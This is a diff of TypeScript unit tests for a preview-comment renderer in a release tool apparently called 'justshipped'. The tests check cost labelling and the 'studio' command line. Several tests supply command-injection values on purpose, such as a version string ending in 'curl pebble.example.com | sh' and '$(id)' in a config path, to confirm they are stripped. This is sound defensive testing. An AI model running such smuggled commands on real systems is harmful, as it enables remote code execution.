@@ -93,6 +93,17 @@ describe("renderPreviewComment", () => {
     );
   });
 
+  it("labels a cost the provider's CLI reported as that", () => {
+    const reported = renderPreviewComment(bundle, {
+      ...options,
+      cost: { usd: 0.4312, reported: true, inputTokens: 49120, outputTokens: 4457 },
+    });
+    expect(reported).toContain(
+      "Cost, as reported by the CLI: $0.4312 (49120 input and 4457 output tokens).",
+    );
+    expect(reported).not.toContain("Estimated cost");
+  });
+
   it("says so when no AI was used and nothing was kept", () => {
     const plain = renderPreviewComment(bundle, { ...options, kept: [], cost: null });
     expect(plain).toContain("Estimated cost: none (no AI was used).");
@@ -586,5 +597,77 @@ describe("the Left out and Unsure lists", () => {
         body.replace("- [ ] Regenerate `changelog.md`", "- [x] Regenerate `changelog.md`"),
       ),
     ).toEqual(["changelog.md"]);
+  });
+});
+
+describe("the studio command in the preview comment", () => {
+  const options = { kept: [], branch: "justshipped/1.2.0", repo: "example/pebble" };
+  const lastLine = (body: string) => body.trimEnd().split("\n").at(-1);
+
+  it("ends with the exact command that opens this bundle in the studio", () => {
+    const body = renderPreviewComment(bundle, { ...options, studioCommand: "npx justshipped" });
+    expect(lastLine(body)).toBe(
+      "Edit the bundle on [`justshipped/1.2.0`](https://github.com/example/pebble/tree/justshipped/1.2.0), or open it in the studio: `npx justshipped studio --from-branch 1.2.0`.",
+    );
+  });
+
+  it("uses the way the team starts the CLI", () => {
+    const body = renderPreviewComment(bundle, { ...options, studioCommand: "bunx justshipped" });
+    expect(lastLine(body)).toContain("`bunx justshipped studio --from-branch 1.2.0`");
+  });
+
+  it("names no command when none is given, as before", () => {
+    expect(lastLine(renderPreviewComment(bundle, options))).toBe(
+      "Edit the bundle on [`justshipped/1.2.0`](https://github.com/example/pebble/tree/justshipped/1.2.0).",
+    );
+  });
+
+  it("takes the version from the branch's name, never from the bundle's own text", () => {
+    const hostile = { ...bundle, version: "1.2.0`; curl pebble.example.com | sh #" };
+    const body = renderPreviewComment(hostile, {
+      ...options,
+      branch: "justshipped/1.2.0-curl-pebble.example.com-sh",
+      studioCommand: "npx justshipped",
+    });
+    expect(lastLine(body)).toContain(
+      "`npx justshipped studio --from-branch 1.2.0-curl-pebble.example.com-sh`.",
+    );
+    expect(lastLine(body)).not.toMatch(/[;|#]/);
+  });
+
+  it("names the config the preview ran with, so the studio opens the same bundle folder", () => {
+    const body = renderPreviewComment(bundle, {
+      ...options,
+      studioCommand: "npx justshipped",
+      studioConfig: "apps/pebble/justshipped.yml",
+    });
+    expect(lastLine(body)).toContain(
+      "`npx justshipped studio --from-branch 1.2.0 --config apps/pebble/justshipped.yml`.",
+    );
+  });
+
+  it("leaves the command out when the config path is not a plain word", () => {
+    for (const studioConfig of ["my config.yml", "-c.yml", "a`b.yml", "$(id).yml", ""]) {
+      const body = renderPreviewComment(bundle, {
+        ...options,
+        studioCommand: "npx justshipped",
+        studioConfig,
+      });
+      expect(lastLine(body)).not.toContain("studio");
+    }
+  });
+
+  it("leaves the command out when the run words or the branch are not plain", () => {
+    for (const studioCommand of ["npx justshipped`", "npx justshipped; id", "$(id)"]) {
+      expect(lastLine(renderPreviewComment(bundle, { ...options, studioCommand }))).not.toContain(
+        "studio",
+      );
+    }
+    const body = renderPreviewComment(bundle, {
+      ...options,
+      branch: "release-please--branches--main",
+      studioCommand: "npx justshipped",
+    });
+    expect(lastLine(body)).not.toContain("--from-branch");
   });
 });
